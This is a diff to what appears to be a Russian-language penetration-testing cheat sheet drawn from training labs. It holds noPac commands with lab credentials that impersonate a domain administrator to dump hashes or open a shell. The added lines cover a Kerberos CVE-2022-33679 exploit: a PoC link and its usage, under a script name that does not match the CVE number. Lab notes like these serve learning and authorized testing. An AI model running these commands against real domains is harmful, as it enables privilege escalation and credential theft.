@@ -1952,6 +1952,17 @@ rsync 10.129.228.37::public/flag.txt flag.txt
 	python3 noPac.py INLANEFREIGHT.LOCAL/forend:Klmcargo2 -dc-ip 172.16.5.5  -dc-host ACADEMY-EA-DC01 --impersonate administrator -use-ldap -dump -just-dc-user INLANEFREIGHT/administrator   --- дампим админ
 
 	python3 ~/tools/noPac/noPac.py inlanefreight.local/aneudy:'Ilovemusic01' -dc-ip 10.129.4.72 -dc-host DC03 -shell --impersonate administrator -use-ldap		---получить шелл!!!
+	
+# CVE-2022-33679 это уязвимость повышения привилегий в протоколе Kerberos операционной системы Windows. Она позволяет неаутентифицированному злоумышленнику при определенных условиях получить учетные данные целевой учетной записи и повысить свои привилегии в домене
+	
+	https://github.com/Bdenneu/CVE-2022-33679?ysclid=mwbs6nmrqh738779237
+	
+	<img width="1479" height="301" alt="изображение" src="https://github.com/user-attachments/assets/32fde0f9-9f75-4b7c-b698-c2100d37c566" />
+	
+	CVE-2022-33079.py [-h] [-ts] [-debug] [-dc-ip ip address] target serverName
+	
+	python3 CVE-2022-33079.py kanto.local/james DC01
+	
 # CertiGhost CVE 2026-54121 (уязвимость цетра сертификации)
 
 		https://github.com/aniqfakhrul/CVE-2026-54121
